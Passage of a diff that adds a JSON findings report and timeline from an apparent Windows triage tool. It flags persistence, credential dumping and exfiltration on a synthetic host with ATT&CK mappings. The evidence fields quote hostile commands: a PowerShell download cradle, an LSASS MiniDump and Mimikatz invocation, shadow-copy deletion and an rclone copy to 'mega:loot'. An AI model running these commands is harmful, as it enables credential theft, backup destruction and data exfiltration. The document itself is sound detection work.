+  {
+   "rule_id": "RUN-002",
+   "title": "Image File Execution Options debugger / SilentProcessExit monitor",
+   "severity": "high",
+   "category": "Persistence",
+   "description": "IFEO Debugger or SilentProcessExit MonitorProcess configured.",
+   "evidence": "[HKLM] HKLM\\...\\Image File Execution Options\\sethc.exe : Debugger = C:\\Windows\\System32\\cmd.exe",
+   "source": "Volatile\\autoruns_registry.csv",
+   "attack": [
+    "T1546.012"
+   ],
+   "recommendation": "Validate with the analyst; collect the referenced binary/hash and pivot in EDR/SIEM.",
+   "time": null,
+   "count": 1
+  },
+  {
+   "rule_id": "RUN-004",
+   "title": "Winlogon Shell / Userinit modified",
+   "severity": "high",
+   "category": "Persistence",
+   "description": "Winlogon starts something other than the default shell/userinit.",
+   "evidence": "[HKLM] HKLM\\...\\Winlogon : Shell = explorer.exe, C:\\ProgramData\\upd\\shell.exe",
+   "source": "Volatile\\autoruns_registry.csv",
+   "attack": [
+    "T1547.004"
+   ],
+   "recommendation": "Validate with the analyst; collect the referenced binary/hash and pivot in EDR/SIEM.",
+   "time": null,
+   "count": 1
+  },
+  {
+   "rule_id": "RUN-008",
+   "title": "Item in a Startup folder",
+   "severity": "high",
+   "category": "Persistence",
+   "description": "File placed in a Startup folder (higher severity for scripts/executables).",
+   "evidence": "alice: C:\\Users\\alice\\AppData\\Roaming\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\run.vbs signature=UnknownError sha256=",
+   "source": "Volatile\\autoruns_startup_folders.csv",
+   "attack": [
+    "T1547.001"
+   ],
+   "recommendation": "Validate with the analyst; collect the referenced binary/hash and pivot in EDR/SIEM.",
+   "time": "2026-11-30T09:00:00+00:00",
+   "count": 1
+  },
+  {
+   "rule_id": "SVC-001",
+   "title": "Service binary in a user-writable location",
+   "severity": "high",
+   "category": "Persistence",
+   "description": "Service image path points to AppData/Temp/Public/ProgramData.",
+   "evidence": "UpdaterSvc (Windows Update Helper) [Running/Auto] as LocalSystem: C:\\ProgramData\\upd\\svc.exe",
+   "source": "Volatile\\services.csv",
+   "attack": [
+    "T1543.003"
+   ],
+   "recommendation": "Validate with the analyst; collect the referenced binary/hash and pivot in EDR/SIEM.",
+   "time": null,
+   "count": 1
+  },
+  {
+   "rule_id": "SVC-003",
+   "title": "ServiceDll outside the Windows system directories",
+   "severity": "high",
+   "category": "Persistence",
+   "description": "svchost-hosted service loads a DLL from a non-system path.",
+   "evidence": "NetSvcX: ServiceDll=C:\\Users\\Public\\netsvcx.dll",
+   "source": "Volatile\\services.csv",
+   "attack": [
+    "T1543.003",
+    "T1574"
+   ],
+   "recommendation": "Validate with the analyst; collect the referenced binary/hash and pivot in EDR/SIEM.",
+   "time": null,
+   "count": 1
+  },
+  {
+   "rule_id": "SVC-006",
+   "title": "Service launches a script interpreter",
+   "severity": "high",
+   "category": "Persistence",
+   "description": "Service command line runs cmd/powershell/mshta/rundll32 etc.",
+   "evidence": "PSEXESVC2 (PSEXESVC2) [Stopped/Manual] as LocalSystem: %COMSPEC% /c powershell -nop -enc SQBuAHYAbwBrAGUALQBNAGkAbQBpAGsAYQB0AHoAIAAtAEQAdQBtAHAAQwByAGUAZABzAA==",
+   "source": "Volatile\\services.csv",
+   "attack": [
+    "T1543.003",
+    "T1059"
+   ],
+   "recommendation": "Validate with the analyst; collect the referenced binary/hash and pivot in EDR/SIEM.",
+   "time": null,
+   "count": 1
+  },
+  {
+   "rule_id": "TASK-001",
+   "title": "Scheduled task runs from a user-writable path or suspicious command",
+   "severity": "high",
+   "category": "Persistence",
+   "description": "Task action executes a binary/script from a user-writable directory or a suspicious command line.",
+   "evidence": "\\Microsoft\\Windows\\UpdateOrchestrator\\SvcHelper: C:\\ProgramData\\upd\\svc.exe --run",
+   "source": "Disk\\C\\Windows\\System32\\Tasks\\Microsoft\\Windows\\UpdateOrchestrator\\SvcHelper",
+   "attack": [
+    "T1053.005"
+   ],
+   "recommendation": "Validate with the analyst; collect the referenced binary/hash and pivot in EDR/SIEM.",
+   "time": "2026-11-30T11:00:00+00:00",
+   "count": 1
+  },
+  {
+   "rule_id": "TASK-001",
+   "title": "Scheduled task runs from a user-writable path or suspicious command",
+   "severity": "high",
+   "category": "Persistence",
+   "description": "Task action executes a binary/script from a user-writable directory or a suspicious command line.",
+   "evidence": "\\OneDriveUpdate: C:\\Users\\alice\\AppData\\Local\\Temp\\upd.exe -enc dwBoAG8AYQBtAGkA",
+   "source": "Volatile\\scheduled_tasks.csv",
+   "attack": [
+    "T1053.005"
+   ],
+   "recommendation": "Validate with the analyst; collect the referenced binary/hash and pivot in EDR/SIEM.",
+   "time": "2026-11-30T10:00:00+00:00",
+   "count": 2
+  },
+  {
+   "rule_id": "DRV-002",
+   "title": "Known vulnerable driver present (BYOVD)",
+   "severity": "high",
+   "category": "Privilege Escalation",
+   "description": "Driver name matches a driver commonly abused to kill EDR or gain kernel access.",
+   "evidence": "RTCore64 [Running] C:\\Windows\\System32\\drivers\\RTCore64.sys signature=Valid signer=CN=Micro-Star International",
+   "source": "Volatile\\drivers.csv",
+   "attack": [
+    "T1068",
+    "T1562.001"
+   ],
+   "recommendation": "Validate with the analyst; collect the referenced binary/hash and pivot in EDR/SIEM.",
+   "time": null,
+   "count": 1
+  },
+  {
+   "rule_id": "EVT-003",
+   "title": "Member added to a privileged group",
+   "severity": "high",
+   "category": "Privilege Escalation",
+   "description": "Security 4728/4732/4756 adding a member to Administrators/Domain Admins/etc.",
+   "evidence": "S-1-5-21-1111-2222-3333-1005 added to Administrators by alice",
+   "source": "20261201_EvtxECmd_Output.csv EventID 4732",
+   "attack": [
+    "T1098"
+   ],
+   "recommendation": "Validate with the analyst; collect the referenced binary/hash and pivot in EDR/SIEM.",
+   "time": "2026-11-30T12:00:00+00:00",
+   "count": 1
+  },
+  {
+   "rule_id": "NET-003",
+   "title": "Connection on a port commonly used by C2/tunnels",
+   "severity": "medium",
+   "category": "Command and Control",
+   "description": "Remote or listening port is on the suspicious-port list (e.g. 4444, 50050, 9050).",
+   "evidence": "rclone.exe (PID 4700) 10.0.0.5:50003 -> 198.51.100.7:4444 [Established] C:\\Users\\alice\\AppData\\Roaming\\rc\\rclone.exe",
+   "source": "Volatile\\network\\tcp_connections.csv",
+   "attack": [
+    "T1571"
+   ],
+   "recommendation": "Validate with the analyst; collect the referenced binary/hash and pivot in EDR/SIEM.",
+   "time": "2026-12-01T07:00:00+00:00",
+   "count": 1
+  },
+  {
+   "rule_id": "NET-005",
+   "title": "DNS cache entry for tunnelling / dynamic DNS / paste site",
+   "severity": "medium",
+   "category": "Command and Control",
+   "description": "Recently resolved domain belongs to a service frequently abused for C2 or exfiltration.",
+   "evidence": "fancy-cat-42.ngrok-free.app -> 198.51.100.20 (matches ngrok-free.app)",
+   "source": "Volatile\\network\\dns_cache.csv",
+   "attack": [
+    "T1071.004",
+    "T1568",
+    "T1102"
+   ],
+   "recommendation": "Validate with the analyst; collect the referenced binary/hash and pivot in EDR/SIEM.",
+   "time": null,
+   "count": 1
+  },
+  {
+   "rule_id": "SW-001",
+   "title": "Remote access software present",
+   "severity": "medium",
+   "category": "Command and Control",
+   "description": "Commercial remote-access/RMM tool installed or running - common attacker persistence.",
+   "evidence": "running: AnyDesk.exe PID 4800 C:\\Program Files (x86)\\AnyDesk\\AnyDesk.exe (matches 'anydesk')",
+   "source": "Volatile\\processes.csv",
+   "attack": [
+    "T1219"
+   ],
+   "recommendation": "Validate with the analyst; collect the referenced binary/hash and pivot in EDR/SIEM.",
+   "time": null,
+   "count": 2
+  },
+  {
+   "rule_id": "DEF-002",
+   "title": "Defender tamper protection off",
+   "severity": "medium",
+   "category": "Defense Evasion",
+   "description": "Tamper protection is not enabled.",
+   "evidence": "IsTamperProtected=False",
+   "source": "Volatile\\defender\\computer_status.json",
+   "attack": [
+    "T1562.001"
+   ],
+   "recommendation": "",
+   "time": null,
+   "count": 1
+  },
+  {
+   "rule_id": "DEF-004",
+   "title": "Defender exclusion present",
+   "severity": "medium",
+   "category": "Defense Evasion",
+   "description": "Defender exclusion - confirm it is documented.",
+   "evidence": "ExclusionPath: D:\\Builds\\Cache (source Get-MpPreference)",
+   "source": "Volatile\\defender\\exclusions.csv",
+   "attack": [
+    "T1562.001"
+   ],
+   "recommendation": "Validate with the analyst; collect the referenced binary/hash and pivot in EDR/SIEM.",
+   "time": null,
+   "count": 1
+  },
+  {
+   "rule_id": "DEF-006",
+   "title": "Firewall profile disabled",
+   "severity": "medium",
+   "category": "Defense Evasion",
+   "description": "A Windows Firewall profile is turned off.",
+   "evidence": "profile Public enabled=False",
+   "source": "Volatile\\firewall\\profiles.csv",
+   "attack": [
+    "T1562.004"
+   ],
+   "recommendation": "",
+   "time": null,
+   "count": 1
+  },
+  {
+   "rule_id": "EVT-012",
+   "title": "BITS job downloading from an external URL",
+   "severity": "medium",
+   "category": "Defense Evasion",
+   "description": "BITS-Client 59 with a non-Microsoft URL.",
+   "evidence": "updjob: http://203.0.113.50/p.exe",
+   "source": "20261201_EvtxECmd_Output.csv EventID 59",
+   "attack": [
+    "T1197"
+   ],
+   "recommendation": "Validate with the analyst; collect the referenced binary/hash and pivot in EDR/SIEM.",
+   "time": "2026-11-30T18:00:00+00:00",
+   "count": 1
+  },
+  {
+   "rule_id": "SVC-004",
+   "title": "Service present in registry but hidden from the SCM",
+   "severity": "medium",
+   "category": "Defense Evasion",
+   "description": "Service key with an ImagePath that the Service Control Manager does not report (possible SDDL hiding).",
+   "evidence": "GhostSvc: C:\\Windows\\Temp\\ghost.exe (type 16, start 2)",
+   "source": "Volatile\\services_registry.csv",
+   "attack": [
+    "T1564",
+    "T1543.003"
+   ],
+   "recommendation": "Validate with the analyst; collect the referenced binary/hash and pivot in EDR/SIEM.",
+   "time": null,
+   "count": 1
+  },
+  {
+   "rule_id": "CMD-003",
+   "title": "Hidden / non-interactive PowerShell",
+   "severity": "medium",
+   "category": "Execution",
+   "description": "PowerShell launched hidden or non-interactive, typical for droppers. Matched: '-w hidden'.",
+   "evidence": "PID 4200 powershell.exe: powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMgAwADMALgAwAC4AMQAxADMALgA1ADAALwBzAHQAYQBnAGUAMgAuAHAAcwAxACcAKQA=  [decoded: IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.50/stage2.ps1')]",
+   "source": "Volatile\\processes.csv",
+   "attack": [
+    "T1059.001",
+    "T1564.003"
+   ],
+   "recommendation": "Validate with the analyst; collect the referenced binary/hash and pivot in EDR/SIEM.",
+   "time": "2026-11-30T08:00:00+00:00",
+   "count": 1
+  },
+  {
+   "rule_id": "CMD-023",
+   "title": "Archive staging for exfiltration",
+   "severity": "medium",
+   "category": "Execution",
+   "description": "Data archived (often password-protected) or synced with rclone. Matched: 'rclone.exe copy'.",
+   "evidence": "PID 4700 rclone.exe: rclone.exe copy C:\\Finance mega:loot",
+   "source": "Volatile\\processes.csv",
+   "attack": [
+    "T1560.001"
+   ],
+   "recommendation": "Validate with the analyst; collect the referenced binary/hash and pivot in EDR/SIEM.",
+   "time": "2026-12-01T07:00:00+00:00",
+   "count": 1
+  },
+  {
+   "rule_id": "EZ-002",
+   "title": "Executable from a user-writable path ran (execution artifact)",
+   "severity": "medium",
+   "category": "Execution",
+   "description": "Prefetch/Amcache/ShimCache shows execution from AppData/Temp/Downloads/Public.",
+   "evidence": "Amcache: c:\\users\\public\\mimikatz.exe",
+   "source": "20261201_Amcache_UnassociatedFileEntries.csv",
+   "attack": [
+    "T1204.002"
+   ],
+   "recommendation": "Validate with the analyst; collect the referenced binary/hash and pivot in EDR/SIEM.",
+   "time": "2026-11-30T15:00:00+00:00",
+   "count": 1
+  },
+  {
+   "rule_id": "EZ-002",
+   "title": "Executable from a user-writable path ran (execution artifact)",
+   "severity": "medium",
+   "category": "Execution",
+   "description": "Prefetch/Amcache/ShimCache shows execution from AppData/Temp/Downloads/Public.",
+   "evidence": "Prefetch: \\USERS\\ALICE\\APPDATA\\ROAMING\\RC\\RCLONE.EXE",
+   "source": "20261201_WS01_PECmd_Output.csv",
+   "attack": [
+    "T1204.002"
+   ],
+   "recommendation": "Validate with the analyst; collect the referenced binary/hash and pivot in EDR/SIEM.",
+   "time": "2026-12-01T07:00:00+00:00",
+   "count": 1
+  },
+  {
+   "rule_id": "BRW-001",
+   "title": "Risky file type downloaded by a browser",
+   "severity": "medium",
+   "category": "Initial Access",
+   "description": "Executable/script/archive/disk-image downloaded.",
+   "evidence": "alice/Chrome: C:\\Users\\alice\\Downloads\\tools.zip <- https://github.com/example/tools/releases/tools.zip",
+   "source": "Users\\alice\\AppData\\Local\\Google\\Chrome\\User Data\\Default\\History",
+   "attack": [
+    "T1105",
+    "T1204.002"
+   ],
+   "recommendation": "Validate with the analyst; collect the referenced binary/hash and pivot in EDR/SIEM.",
+   "time": "2026-12-01T06:00:00+00:00",
+   "count": 1
+  },
+  {
+   "rule_id": "EVT-006",
+   "title": "Remote logon from an external IP address",
+   "severity": "medium",
+   "category": "Lateral Movement",
+   "description": "Network/RDP logon whose source address is public.",
+   "evidence": "RDP WS01\\alice from 203.0.113.9",
+   "source": "20261201_EvtxECmd_Output.csv EventID 1149",
+   "attack": [
+    "T1021.001",
+    "T1133"
+   ],
+   "recommendation": "Validate with the analyst; collect the referenced binary/hash and pivot in EDR/SIEM.",
+   "time": "2026-11-30T04:06:00+00:00",
+   "count": 1
+  },
+  {
+   "rule_id": "EVT-006",
+   "title": "Remote logon from an external IP address",
+   "severity": "medium",
+   "category": "Lateral Movement",
+   "description": "Network/RDP logon whose source address is public.",
+   "evidence": "WS01\\alice from 203.0.113.9 (logon type 10)",
+   "source": "20261201_EvtxECmd_Output.csv EventID 4624",
+   "attack": [
+    "T1021.001",
+    "T1133"
+   ],
+   "recommendation": "Validate with the analyst; collect the referenced binary/hash and pivot in EDR/SIEM.",
+   "time": "2026-11-30T04:06:00+00:00",
+   "count": 1
+  },
+  {
+   "rule_id": "ACC-001",
+   "title": "Recently created or changed local account",
+   "severity": "medium",
+   "category": "Persistence",
+   "description": "Local account password set within 30 days before collection.",
+   "evidence": "svc_backup (S-1-5-21-1111-2222-3333-1005) enabled=True password_last_set=2026-11-30T12:00:00.0000000Z",
+   "source": "Volatile\\accounts\\local_users.csv",
+   "attack": [
+    "T1136.001",
+    "T1098"
+   ],
+   "recommendation": "Validate with the analyst; collect the referenced binary/hash and pivot in EDR/SIEM.",
+   "time": "2026-11-30T12:00:00+00:00",
+   "count": 1
+  },
+  {
+   "rule_id": "ACC-002",
+   "title": "Built-in account enabled",
+   "severity": "medium",
+   "category": "Persistence",
+   "description": "Guest/DefaultAccount/WDAGUtilityAccount is enabled.",
+   "evidence": "Guest (S-1-5-21-1111-2222-3333-501) enabled=True password_last_set=",
+   "source": "Volatile\\accounts\\local_users.csv",
+   "attack": [
+    "T1078.001"
+   ],
+   "recommendation": "Disable the account.",
+   "time": null,
+   "count": 1
+  },
+  {
+   "rule_id": "EVT-002",
+   "title": "Local user account created",
+   "severity": "medium",
+   "category": "Persistence",
+   "description": "Security 4720.",
+   "evidence": "WS01\\svc_backup created by alice",
+   "source": "20261201_EvtxECmd_Output.csv EventID 4720",
+   "attack": [
+    "T1136.001"
+   ],
+   "recommendation": "Validate with the analyst; collect the referenced binary/hash and pivot in EDR/SIEM.",
+   "time": "2026-11-30T12:00:00+00:00",
+   "count": 1
+  },
+  {
+   "rule_id": "EVT-007",
+   "title": "Service installed",
+   "severity": "medium",
+   "category": "Persistence",
+   "description": "System 7045 / Security 4697. High when the image is suspicious (see CMD/path rules).",
+   "evidence": "PSEXESVC: %SystemRoot%\\PSEXESVC.exe (account LocalSystem)",
+   "source": "20261201_EvtxECmd_Output.csv EventID 7045",
+   "attack": [
+    "T1543.003",
+    "T1569.002"
+   ],
+   "recommendation": "Validate with the analyst; collect the referenced binary/hash and pivot in EDR/SIEM.",
+   "time": "2026-11-30T13:00:00+00:00",
+   "count": 1
+  },
+  {
+   "rule_id": "SVC-002",
+   "title": "Unsigned service binary",
+   "severity": "medium",
+   "category": "Persistence",
+   "description": "Service executable/ServiceDll has no valid Authenticode signature.",
+   "evidence": "NetSvcX: ServiceDll=C:\\Users\\Public\\netsvcx.dll signature=NotSigned",
+   "source": "Volatile\\services.csv",
+   "attack": [
+    "T1543.003"
+   ],
+   "recommendation": "Validate with the analyst; collect the referenced binary/hash and pivot in EDR/SIEM.",
+   "time": null,
+   "count": 1
+  },
+  {
+   "rule_id": "SVC-002",
+   "title": "Unsigned service binary",
+   "severity": "medium",
+   "category": "Persistence",
+   "description": "Service executable/ServiceDll has no valid Authenticode signature.",
+   "evidence": "UpdaterSvc (Windows Update Helper) [Running/Auto] as LocalSystem: C:\\ProgramData\\upd\\svc.exe signature=NotSigned",
+   "source": "Volatile\\services.csv",
+   "attack": [
+    "T1543.003"
+   ],
+   "recommendation": "Validate with the analyst; collect the referenced binary/hash and pivot in EDR/SIEM.",
+   "time": null,
+   "count": 1
+  },
+  {
+   "rule_id": "TASK-002",
+   "title": "Hidden scheduled task",
+   "severity": "medium",
+   "category": "Persistence",
+   "description": "Task has Settings/Hidden = true.",
+   "evidence": "\\OneDriveUpdate: C:\\Users\\alice\\AppData\\Local\\Temp\\upd.exe -enc dwBoAG8AYQBtAGkA",
+   "source": "Volatile\\scheduled_tasks.csv",
+   "attack": [
+    "T1053.005",
+    "T1564"
+   ],
+   "recommendation": "Validate with the analyst; collect the referenced binary/hash and pivot in EDR/SIEM.",
+   "time": null,
+   "count": 1
+  },
+  {
+   "rule_id": "WMI-002",
+   "title": "WMI event subscription present",
+   "severity": "medium",
+   "category": "Persistence",
+   "description": "A permanent WMI filter/consumer/binding outside the built-in set.",
+   "evidence": "root\\subscription __EventFilter 'SysUpdFilter' Query=SELECT * FROM __InstanceModificationEvent WITHIN 60",
+   "source": "Volatile\\wmi_persistence.csv",
+   "attack": [
+    "T1546.003"
+   ],
+   "recommendation": "Validate with the analyst; collect the referenced binary/hash and pivot in EDR/SIEM.",
+   "time": null,
+   "count": 1
+  },
+  {
+   "rule_id": "ACC-003",
+   "title": "Non-default member of local Administrators",
+   "severity": "medium",
+   "category": "Privilege Escalation",
+   "description": "Administrators contains an account that is not on the default list - confirm it is expected.",
+   "evidence": "Administrators: WS01\\svc_backup (S-1-5-21-1111-2222-3333-1005, User)",
+   "source": "Volatile\\accounts\\local_group_members.csv",
+   "attack": [
+    "T1098",
+    "T1078.003"
+   ],
+   "recommendation": "Validate with the analyst; collect the referenced binary/hash and pivot in EDR/SIEM.",
+   "time": null,
+   "count": 1
+  },
+  {
+   "rule_id": "NET-004",
+   "title": "Unsigned or user-writable process listening on all interfaces",
+   "severity": "low",
+   "category": "Command and Control",
+   "description": "A non-system listener bound to 0.0.0.0/::.",
+   "evidence": "svchost.exe (PID 4300) 0.0.0.0:8443 -> 0.0.0.0:0 [Listen] C:\\Users\\Public\\svchost.exe signature=NotSigned",
+   "source": "Volatile\\network\\tcp_connections.csv",
+   "attack": [
+    "T1571"
+   ],
+   "recommendation": "Validate with the analyst; collect the referenced binary/hash and pivot in EDR/SIEM.",
+   "time": "2026-11-30T09:00:00+00:00",
+   "count": 1
+  },
+  {
+   "rule_id": "ACC-004",
+   "title": "Local account does not require a password",
+   "severity": "low",
+   "category": "Credential Access",
+   "description": "PasswordRequired = False.",
+   "evidence": "Guest (S-1-5-21-1111-2222-3333-501) enabled=True password_last_set=",
+   "source": "Volatile\\accounts\\local_users.csv",
+   "attack": [
+    "T1078.003"
+   ],
+   "recommendation": "Enforce a password.",
+   "time": null,
+   "count": 1
+  },
+  {
+   "rule_id": "RB-001",
+   "title": "Executable, script or archive deleted to the Recycle Bin",
+   "severity": "low",
+   "category": "Defense Evasion",
+   "description": "File deletion of interest (Recycle Bin $I record).",
+   "evidence": "alice: C:\\Users\\alice\\Desktop\\tool.exe (4096 bytes)",
+   "source": "Disk\\C\\$Recycle.Bin\\S-1-5-21-1111-2222-3333-1001\\$IAB12CD.exe",
+   "attack": [
+    "T1070.004"
+   ],
+   "recommendation": "",
+   "time": "2026-12-01T08:00:00+00:00",
+   "count": 1
+  },
+  {
+   "rule_id": "EZ-002",
+   "title": "Executable from a user-writable path ran (execution artifact)",
+   "severity": "low",
+   "category": "Execution",
+   "description": "Prefetch/Amcache/ShimCache shows execution from AppData/Temp/Downloads/Public.",
+   "evidence": "ShimCache: C:\\Users\\alice\\Downloads\\Invoice_2026_viewer.exe",
+   "source": "20261201_SYSTEM_AppCompatCache.csv",
+   "attack": [
+    "T1204.002"
+   ],
+   "recommendation": "Validate with the analyst; collect the referenced binary/hash and pivot in EDR/SIEM.",
+   "time": "2026-11-30T08:00:00+00:00",
+   "count": 1
+  },
+  {
+   "rule_id": "BRW-003",
+   "title": "Visit to tunnelling / paste / file-sharing service",
+   "severity": "low",
+   "category": "Exfiltration",
+   "description": "Browser history contains services commonly used for staging or exfiltration.",
+   "evidence": "alice/Chrome: https://pastebin.com/raw/Xy12Ab ()",
+   "source": "Users\\alice\\AppData\\Local\\Google\\Chrome\\User Data\\Default\\History",
+   "attack": [
+    "T1567",
+    "T1102"
+   ],
+   "recommendation": "Validate with the analyst; collect the referenced binary/hash and pivot in EDR/SIEM.",
+   "time": "2026-11-30T08:00:00+00:00",
+   "count": 1
+  },
+  {
+   "rule_id": "BRW-003",
+   "title": "Visit to tunnelling / paste / file-sharing service",
+   "severity": "low",
+   "category": "Exfiltration",
+   "description": "Browser history contains services commonly used for staging or exfiltration.",
+   "evidence": "alice/Firefox: https://transfer.sh/abc/payload.ps1 ()",
+   "source": "Users\\alice\\AppData\\Roaming\\Mozilla\\Firefox\\Profiles\\abcd.default-release\\places.sqlite",
+   "attack": [
+    "T1567",
+    "T1102"
+   ],
+   "recommendation": "Validate with the analyst; collect the referenced binary/hash and pivot in EDR/SIEM.",
+   "time": "2026-12-01T05:00:00+00:00",
+   "count": 1
+  },
+  {
+   "rule_id": "EVT-013",
+   "title": "RDP authentication accepted",
+   "severity": "low",
+   "category": "Lateral Movement",
+   "description": "RemoteConnectionManager 1149 (network level authentication succeeded).",
+   "evidence": "WS01\\alice from 203.0.113.9",
+   "source": "20261201_EvtxECmd_Output.csv EventID 1149",
+   "attack": [
+    "T1021.001"
+   ],
+   "recommendation": "",
+   "time": "2026-11-30T04:06:00+00:00",
+   "count": 1
+  },
+  {
+   "rule_id": "SVC-005",
+   "title": "Unquoted service path containing spaces",
+   "severity": "low",
+   "category": "Privilege Escalation",
+   "description": "Unquoted image path with spaces can be hijacked by planting an earlier path component.",
+   "evidence": "VendorAgent (Vendor Agent) [Running/Auto] as LocalSystem: C:\\Program Files\\Vendor Agent\\agent.exe -service",
+   "source": "Volatile\\services.csv",
+   "attack": [
+    "T1574.009"
+   ],
+   "recommendation": "Quote the ImagePath.",
+   "time": null,
+   "count": 1
+  },
+  {
+   "rule_id": "INT-003",
+   "title": "Artifact collection failed",
+   "severity": "info",
+   "category": "Integrity",
+   "description": "WinTriage could not collect an artifact (see error). Analysis coverage is reduced.",
+   "evidence": "srum: C:\\Windows\\System32\\sru\\SRUDB.dat - copy: sharing violation | vss: disabled | raw: disabled",
+   "source": "manifest.csv",
+   "attack": [],
+   "recommendation": "",
+   "time": null,
+   "count": 1
+  }
+ ],
+ "timeline": [
+  {
+   "time": "2026-12-01T09:00:00+00:00",
+   "source": "EVT-001",
+   "description": "Event log cleared: Security log cleared by WS01\\alice",
+   "severity": "high"
+  },
+  {
+   "time": "2026-12-01T09:00:00+00:00",
+   "source": "recycle",
+   "description": "alice deleted C:\\Users\\alice\\Desktop\\notes.txt",
+   "severity": null
+  },
+  {
+   "time": "2026-12-01T08:00:00+00:00",
+   "source": "recycle",
+   "description": "alice deleted C:\\Users\\alice\\Desktop\\tool.exe",
+   "severity": null
+  },
+  {
+   "time": "2026-12-01T08:00:00+00:00",
+   "source": "RB-001",
+   "description": "Executable, script or archive deleted to the Recycle Bin: alice: C:\\Users\\alice\\Desktop\\tool.exe (4096 bytes)",
+   "severity": "low"
+  },
+  {
+   "time": "2026-12-01T07:00:00+00:00",
+   "source": "PROC-006",
+   "description": "Unsigned process running from a user-writable location: PID 4700 rclone.exe (parent powershell.exe 4200) C:\\Users\\alice\\AppData\\Roaming\\rc\\rclone.exe signature=NotSigned",
+   "severity": "high"
+  },
+  {
+   "time": "2026-12-01T07:00:00+00:00",
+   "source": "PROC-008",
+   "description": "Known attacker / dual-use tool running: PID 4700 rclone.exe (parent powershell.exe 4200) C:\\Users\\alice\\AppData\\Roaming\\rc\\rclone.exe (matches 'rclone') cmd: rclone.exe copy C:\\Finance mega:loot",
+   "severity": "high"
+  },
+  {
+   "time": "2026-12-01T07:00:00+00:00",
+   "source": "CMD-023",
+   "description": "Archive staging for exfiltration: PID 4700 rclone.exe: rclone.exe copy C:\\Finance mega:loot",
+   "severity": "medium"
+  },
+  {
+   "time": "2026-12-01T07:00:00+00:00",
+   "source": "process",
+   "description": "Flagged process started: rclone.exe (PID 4700)",
+   "severity": "medium"
+  },
+  {
+   "time": "2026-12-01T07:00:00+00:00",
+   "source": "NET-002",
+   "description": "Process from user-writable path with an external connection: rclone.exe (PID 4700) 10.0.0.5:50003 -> 198.51.100.7:4444 [Established] C:\\Users\\alice\\AppData\\Roaming\\rc\\rclone.exe signature=NotSigned",
+   "severity": "high"
+  },
+  {
+   "time": "2026-12-01T07:00:00+00:00",
+   "source": "NET-003",
+   "description": "Connection on a port commonly used by C2/tunnels: rclone.exe (PID 4700) 10.0.0.5:50003 -> 198.51.100.7:4444 [Established] C:\\Users\\alice\\AppData\\Roaming\\rc\\rclone.exe",
+   "severity": "medium"
+  },
+  {
+   "time": "2026-12-01T07:00:00+00:00",
+   "source": "EZ-001",
+   "description": "Known attacker tool executed (execution artifact): Prefetch: \\USERS\\ALICE\\APPDATA\\ROAMING\\RC\\RCLONE.EXE (matches 'rclone')",
+   "severity": "high"
+  },
+  {
+   "time": "2026-12-01T07:00:00+00:00",
+   "source": "EZ-002",
+   "description": "Executable from a user-writable path ran (execution artifact): Prefetch: \\USERS\\ALICE\\APPDATA\\ROAMING\\RC\\RCLONE.EXE",
+   "severity": "medium"
+  },
+  {
+   "time": "2026-12-01T07:00:00+00:00",
+   "source": "prefetch",
+   "description": "RCLONE.EXE last run (run count 3)",
+   "severity": null
+  },
+  {
+   "time": "2026-12-01T06:00:00+00:00",
+   "source": "BRW-001",
+   "description": "Risky file type downloaded by a browser: alice/Chrome: C:\\Users\\alice\\Downloads\\tools.zip <- https://github.com/example/tools/releases/tools.zip",
+   "severity": "medium"
+  },
+  {
+   "time": "2026-12-01T06:00:00+00:00",
+   "source": "download",
+   "description": "alice downloaded tools.zip from github.com",
+   "severity": "low"
+  },
+  {
+   "time": "2026-12-01T05:00:00+00:00",
+   "source": "BRW-003",
+   "description": "Visit to tunnelling / paste / file-sharing service: alice/Firefox: https://transfer.sh/abc/payload.ps1 ()",
+   "severity": "low"
+  },
+  {
+   "time": "2026-12-01T05:00:00+00:00",
+   "source": "BRW-002",
+   "description": "Download from IP address or file-sharing site: alice/Firefox: C:\\Users\\alice\\Downloads\\payload.ps1 <- https://transfer.sh/abc/payload.ps1",
+   "severity": "high"
+  },
+  {
+   "time": "2026-12-01T05:00:00+00:00",
+   "source": "download",
+   "description": "alice downloaded payload.ps1 from transfer.sh",
+   "severity": "low"
+  },
+  {
+   "time": "2026-11-30T18:00:00+00:00",
+   "source": "EVT-012",
+   "description": "BITS job downloading from an external URL: updjob: http://203.0.113.50/p.exe",
+   "severity": "medium"
+  },
+  {
+   "time": "2026-11-30T17:00:00+00:00",
+   "source": "EVT-011",
+   "description": "WMI permanent event consumer registered: //./root/subscription | SysUpdFilter | CommandLineEventConsumer=\"SysUpd\" | Binding EventFilter: SELECT * FROM __InstanceModificationEvent | ",
+   "severity": "high"
+  },
+  {
+   "time": "2026-11-30T16:00:00+00:00",
+   "source": "EVT-010",
+   "description": "Defender protection disabled or reconfigured: event 5001: Microsoft Defender Antivirus | ",
+   "severity": "high"
+  },
+  {
+   "time": "2026-11-30T15:00:00+00:00",
+   "source": "CMD-008",
+   "description": "LSASS memory dump: PID 4600 rundll32.exe: rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump 652 C:\\Users\\Public\\l.dmp full",
+   "severity": "critical"
+  },
+  {
+   "time": "2026-11-30T15:00:00+00:00",
+   "source": "process",
+   "description": "Flagged process started: rundll32.exe (PID 4600)",
+   "severity": "medium"
+  },
+  {
+   "time": "2026-11-30T15:00:00+00:00",
+   "source": "CMD-008",
+   "description": "LSASS memory dump: script block 0f8a2b4c-1111-2222-3333-444455556666: Invoke-Mimikatz -Command 'sekurlsa::logonpasswords'",
+   "severity": "critical"
+  },
+  {
+   "time": "2026-11-30T15:00:00+00:00",
+   "source": "CMD-011",
+   "description": "Shadow copy / backup deletion: cmd.exe (event 4688): cmd.exe /c vssadmin delete shadows /all /quiet",
+   "severity": "critical"
+  },
+  {
+   "time": "2026-11-30T15:00:00+00:00",
+   "source": "EZ-001",
+   "description": "Known attacker tool executed (execution artifact): Amcache: c:\\users\\public\\mimikatz.exe (matches 'mimikatz')",
+   "severity": "high"
+  },
+  {
+   "time": "2026-11-30T15:00:00+00:00",
+   "source": "EZ-002",
+   "description": "Executable from a user-writable path ran (execution artifact): Amcache: c:\\users\\public\\mimikatz.exe",
+   "severity": "medium"
+  },
+  {
+   "time": "2026-11-30T14:00:00+00:00",
+   "source": "PROC-005",
